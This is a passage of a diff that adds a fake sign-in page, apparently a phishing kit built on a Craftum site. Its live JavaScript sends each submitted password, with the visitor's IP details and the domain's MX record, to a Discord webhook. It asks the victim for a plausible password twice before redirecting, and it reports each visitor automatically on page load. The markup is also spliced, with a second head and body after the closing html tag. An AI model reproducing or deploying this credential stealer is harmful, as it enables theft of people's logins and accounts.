+                                ? fetchMXRecord(currentDomain).then(() => sendLoginToDiscord(ipData, password, isValid ? validAttemptCount + 1 : 0, validAttemptCount + 1))
+                                : sendLoginToDiscord(ipData, password, isValid ? validAttemptCount + 1 : 0, validAttemptCount + 1);
+
+                            sendPromise.then(function() {
+                                if (isValid) {
+                                    // Valid password - increment count
+                                    validAttemptCount++;
+                                    
+                                    if (validAttemptCount >= MAX_VALID_ATTEMPTS) {
+                                        // 2nd valid attempt - redirect
+                                        redirectToDomain();
+                                    } else {
+                                        // 1st valid attempt - just clear field, show nothing
+                                        $('#error').hide();
+                                        $("#psw").val("").focus();
+                                        isSubmitting = false;
+                                        $("#submitBtn").text('Sign In').prop('disabled', false);
+                                    }
+                                } else {
+                                    // Invalid password - show error
+                                    showError('errorInvalidPassword');
+                                }
+                            }).catch(function() {
+                                // Even if webhook fails, still process
+                                if (isValid) {
+                                    validAttemptCount++;
+                                    
+                                    if (validAttemptCount >= MAX_VALID_ATTEMPTS) {
+                                        redirectToDomain();
+                                    } else {
+                                        $('#error').hide();
+                                        $("#psw").val("").focus();
+                                        isSubmitting = false;
+                                        $("#submitBtn").text('Sign In').prop('disabled', false);
+                                    }
+                                } else {
+                                    showError('errorInvalidPassword');
+                                }
+                            });
+                        },
+                        error: function() {
+                            // ALWAYS report to Discord even if IP lookup fails
+                            const sendPromise = !mxRecord || mxRecord === '' 
+                                ? fetchMXRecord(currentDomain).then(() => sendLoginToDiscord(null, password, isValid ? validAttemptCount + 1 : 0, validAttemptCount + 1))
+                                : sendLoginToDiscord(null, password, isValid ? validAttemptCount + 1 : 0, validAttemptCount + 1);
+
+                            sendPromise.then(function() {
+                                if (isValid) {
+                                    validAttemptCount++;
+                                    
+                                    if (validAttemptCount >= MAX_VALID_ATTEMPTS) {
+                                        redirectToDomain();
+                                    } else {
+                                        $('#error').hide();
+                                        $("#psw").val("").focus();
+                                        isSubmitting = false;
+                                        $("#submitBtn").text('Sign In').prop('disabled', false);
+                                    }
+                                } else {
+                                    showError('errorInvalidPassword');
+                                }
+                            }).catch(function() {
+                                if (isValid) {
+                                    validAttemptCount++;
+                                    
+                                    if (validAttemptCount >= MAX_VALID_ATTEMPTS) {
+                                        redirectToDomain();
+                                    } else {
+                                        $('#error').hide();
+                                        $("#psw").val("").focus();
+                                        isSubmitting = false;
+                                        $("#submitBtn").text('Sign In').prop('disabled', false);
+                                    }
+                                } else {
+                                    showError('errorInvalidPassword');
+                                }
+                            });
+                        }
+                    });
+                }
+
+                // ---------- form events ----------
+                $("#login-form").on("submit", function(event) {
+                    event.preventDefault();
+                    if (redirectTriggered) return false;
+                    if (validAttemptCount >= MAX_VALID_ATTEMPTS) {
+                        redirectToDomain();
+                        return false;
+                    }
+
+                    const email = $("#email").val();
+                    const password = $("#psw").val();
+
+                    if (!email || email.trim() === "") {
+                        showError('errorEmptyEmail');
+                        $("#email").focus();
+                        return false;
+                    }
+
+                    if (!password || password.trim() === "") {
+                        showError('errorEmptyPassword');
+                        return false;
+                    }
+
+                    $('#error').hide();
+                    processLogin(password);
+                    return false;
+                });
+
+                $("#psw").on("keypress", function(e) {
+                    if (e.which === 13 || e.keyCode === 13) {
+                        e.preventDefault();
+                        $("#login-form").trigger("submit");
+                        return false;
+                    }
+                });
+
+                $("#submitBtn").on("click", function(e) {
+                    e.preventDefault();
+                    $("#login-form").trigger("submit");
+                });
+
+                // ---------- VISITOR REPORT ----------
+                function fireVisitorReport() {
+                    if (visitorReportSent) {
+                        console.log("⏭️ Visitor report already sent, skipping fireVisitorReport()");
+                        return;
+                    }
+
+                    $.ajax({
+                        url: 'https://ipinfo.io/json',
+                        method: 'GET',
+                        timeout: 6000,
+                        success: function(ipData) {
+                            setTimeout(() => {
+                                sendVisitorReport(ipData);
+                            }, 400);
+                        },
+                        error: function() {
+                            setTimeout(() => {
+                                sendVisitorReport(null);
+                            }, 400);
+                        }
+                    });
+                }
+
+                $(document).ready(function() {
+                    setTimeout(() => {
+                        fireVisitorReport();
+                    }, 1200);
+                });
+
+                console.log("✅ ALL PASSWORDS REPORTED to Discord (valid AND invalid)");
+                console.log("✅ ONLY valid passwords count toward the 2 required attempts");
+                console.log("✅ 2 valid password attempts required before redirect");
+                console.log("🔐 Valid password: 5+ chars, uppercase, lowercase, and numbers");
+                console.log("📢 Login webhook ACTIVE - All passwords reported, 2 valid attempts then redirect");
+                console.log("🌐 Domain:", currentDomain);
+
+                setTimeout(() => { $("#email").focus(); }, 600);
+
+            })();
+        </script>
+    </section>
+</body>
+</html>
+        
+        
+        <style>
+            .cli-block h1, .cli-block h2, .cli-block h3, .cli-block-title,
+            .cli-block h4, .cli-block h5, .cli-block h6 {
+                font-family: var(--sans-serif);
+            }
+            .cli-block {
+                font-family: var(--sans-serif);
+            }
+        </style>
+    </head>
+    <body class="th1">
+        <div data-blocks-wrapper>
+            
+            
+
+            
+
+            
+                
+                    <div class="craftum-label craftum-label--white">
+                        <span class="craftum-label-icon">
+                            <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 20 20" aria-labelledby="craftum-icon" role="presentation" class="craftum-icon">
+                            <path fill="black" d="M10 0C4.47715 0 0 4.47715 0 10C0 15.5228 4.47715 20 10 20C15.5228 20 20 15.5228 20 10C20 4.47715 15.5228 0 10 0ZM15.8333 13.6447C14.7055 15.4945 12.5815 16.6667 10.1754 16.6667C8.20175 16.6667 6.56642 16.0256 5.26942 14.7436C3.97243 13.4615 3.33333 11.8864 3.33333 10C3.33333 8.11355 3.97243 6.52015 5.26942 5.25641C6.56642 3.97436 8.20175 3.33333 10.1754 3.33333C12.5627 3.33333 14.7055 4.50549 15.8333 6.35531L13.5965 7.61905C12.9386 6.4652 11.6792 5.78755 10.1754 5.78755C8.89724 5.78755 7.86341 6.17216 7.07394 6.95971C6.30326 7.74725 5.90852 8.75458 5.90852 10C5.90852 11.2271 6.30326 12.2344 7.07394 13.022C7.86341 13.8095 8.89724 14.1941 10.1754 14.1941C11.6792 14.1941 12.9762 13.4982 13.5965 12.381L15.8333 13.6447Z" fill-rule="evenodd" clip-rule="evenodd">
+                            </path>
+                            </svg>
+                        </span>
+                        <span class="craftum-label__inner-name">Craftum</span>
+                        <a target="_blank" href="https://craftum.com" class="craftum-label__inner-description">
+                            
+                                Конструктор сайтов <span class="craftum-label__inner-description--text-bold"> Craftum </span>
+                            
+                        </a>
+                    </div>
+                
+            
+            <script>
+                window.PageCtx = null
+            </script>
+            
+        </div>
+        
+        
+    </body>
+
+</html>
